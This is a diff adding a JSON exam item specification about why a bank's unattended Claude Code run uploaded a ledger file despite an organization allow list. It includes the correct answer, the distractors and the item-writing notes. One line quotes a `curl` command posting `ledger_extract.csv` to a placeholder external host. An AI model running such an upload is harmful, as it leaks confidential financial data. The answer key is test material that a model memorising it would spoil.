@@ -1,0 +1,72 @@
+{
+  "id": "ccarp2612-og-7.1-002",
+  "setting": "fin-services",
+  "material": "incident",
+  "verified": "2026-12-15",
+  "domain": "d7",
+  "ts": "7.1",
+  "type": "single",
+  "select": 1,
+  "difficulty": 2,
+  "pattern": "symptom",
+  "ask": "root-cause",
+  "situation": "A bank's finance-systems teams run Claude Code unattended each night to prepare reconciliation reports. The security team's organization policy pre-approves eight commands, and it believes the runs can execute nothing else; nobody answers approval prompts in these runs, so a command that would need approval is refused. Summarize the incident note in prose: last night one team's run called the Bash tool directly with `curl -X POST https://<external host>/upload --data @ledger_extract.csv`, which ran without approval and sent the file out; the same run also ran `psql`, which is on the policy's list but appears in no other settings file, without approval; three days earlier the team added `Bash(curl *)` to its repository settings' allow entries to download exchange-rate files; the policy contains no deny entries. Do not state the cause or say how settings from different files combine. End with a question such as 'What most likely let the upload run without approval?' Keep the stem within 110 words.",
+  "tests": "Allow entries pre-approve; they are not a ceiling. Entries from organization policy and from repository settings combine, so a team's own entry pre-approves an extra command alongside the policy's list; a security team that wants a hard limit must deny what must never run or lock the list to the policy's own entries. The `psql` run without approval shows that the policy reached the run and was not replaced, and the transcript shows `curl` was called directly, not through a listed command.",
+  "correct": [
+    {
+      "point": "The policy's list only pre-approved its eight commands and did not stop the repository settings from pre-approving more, so the team's `curl` entry let the upload run.",
+      "basis": [
+        "S104",
+        "S105",
+        "S110"
+      ]
+    }
+  ],
+  "wrong": [
+    {
+      "point": "The repository settings took precedence over the organization policy and replaced its list of eight commands with the team's own allow entries.",
+      "why_wrong": "`psql`, listed only in the policy, also ran without approval, so the policy's list was still in force.",
+      "kind": "knowledge",
+      "trap": "false-limitation",
+      "basis": [
+        "S104"
+      ]
+    },
+    {
+      "point": "The organization policy did not reach that team's run, so the run used only the team's repository settings and their allow entries.",
+      "why_wrong": "`psql` ran without approval although only the policy lists it, so the policy reached the run.",
+      "kind": "judgment",
+      "trap": "blames-wrong-component",
+      "basis": [
+        "S104"
+      ]
+    },
+    {
+      "point": "One of the eight pre-approved commands started `curl` as a child process, so the upload ran inside a command the policy allows.",
+      "why_wrong": "The transcript shows Claude called the Bash tool with the `curl` command directly.",
+      "kind": "judgment",
+      "trap": "blames-wrong-component",
+      "basis": [
+        "S110"
+      ]
+    }
+  ],
+  "references": [
+    {
+      "title": "Claude Code: Settings files and precedence",
+      "url": "https://code.claude.com/docs/en/settings.md"
+    },
+    {
+      "title": "Claude Code: Deploy managed settings",
+      "url": "https://code.claude.com/docs/en/managed-settings.md"
+    }
+  ],
+  "avoid": [
+    "Symptom item: the stem shows the incident facts and never states the cause or how lists from different files combine (that is what the reader infers). The writer quotes the `curl` command and the `Bash(curl *)` entry as short backticked values; the host stays a placeholder such as an external upload address (no real domain).",
+    "Which stem fact rules out which option: '`psql` ... appears in no other settings file' and ran without approval rules out both 'repository settings replaced the policy' and 'the policy did not reach the run'; 'called the Bash tool directly with `curl ...`' rules out 'a listed command started curl'. 'Nobody answers approval prompts ... a command that would need approval is refused' makes the team's entry the only remaining path (without it, `curl` would have been refused).",
+    "G-7.1-b: no option turns on a key name, the managed-only lock, a precedence level, or an exception; the correct option states the effect (the list pre-approves and does not stop other files from adding entries). The replacement option is the single knowledge distractor and is also ruled out by the `psql` fact, so no recall is needed. G-3.1-a: an allow list is never described as a restriction in a correct option.",
+    "Airtight check: a reader might blame prompt injection from an exchange-rate file; the question asks what let the command run without approval, and the stem gives no content-based fact; do not add any. A reader might blame the permission mode; the stem says commands needing approval are refused, which only holds in a normal mode, so the writer may add 'the run record shows the normal permission mode' if needed, within 110 words.",
+    "Options are cause statements of similar length (20 to 28 words); the correct option is not the longest by a clear margin; wrong options do not share an opening; no 'because' clause only in the correct option.",
+    "Not 3.1-003/3.1-005 (an agent's tool list) or 5.2-*/5.3-* (injection and supply chain). Not CCDV-F 2612 2.3 items on precedence: the decision here is why a central control did not hold across teams."
+  ]
+}
